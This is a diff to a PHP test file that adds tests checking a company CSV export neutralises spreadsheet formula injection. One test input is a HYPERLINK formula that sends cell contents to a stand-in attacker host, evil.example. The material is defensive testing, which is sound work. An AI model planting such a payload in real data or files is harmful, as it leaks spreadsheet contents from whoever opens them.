@@ -49,6 +49,30 @@ it('exports the companies with their values', function () {
         ->toContain('Enschede');
 });
 
+it('neutralises cells a spreadsheet would evaluate as a formula', function (string $name) {
+    Company::factory()->create(['name' => $name]);
+
+    $handle = fopen('php://memory', 'r+');
+    fwrite($handle, exportCsv());
+    rewind($handle);
+    fgetcsv($handle, escape: '\\');
+
+    expect(fgetcsv($handle, escape: '\\')[0])->toBe("'".$name);
+})->with([
+    'equals' => '=HYPERLINK("http://evil.example/?"&A2,"x")',
+    'plus' => '+1+1',
+    'minus' => '-1+1',
+    'at' => '@SUM(A1)',
+    'tab' => "\t=1+1",
+    'carriage return' => "\r=1+1",
+]);
+
+it('leaves ordinary cells untouched', function () {
+    Company::factory()->create(['name' => 'Acme BV']);
+
+    expect(exportCsv())->toContain('Acme BV')->not->toContain("'Acme BV");
+});
+
 it('exports only the filtered view', function () {
     Company::factory()->create(['name' => 'Reachable BV', 'email' => 'info@acme.example']);
     Company::factory()->create(['name' => 'Unreachable NV', 'email' => null]);
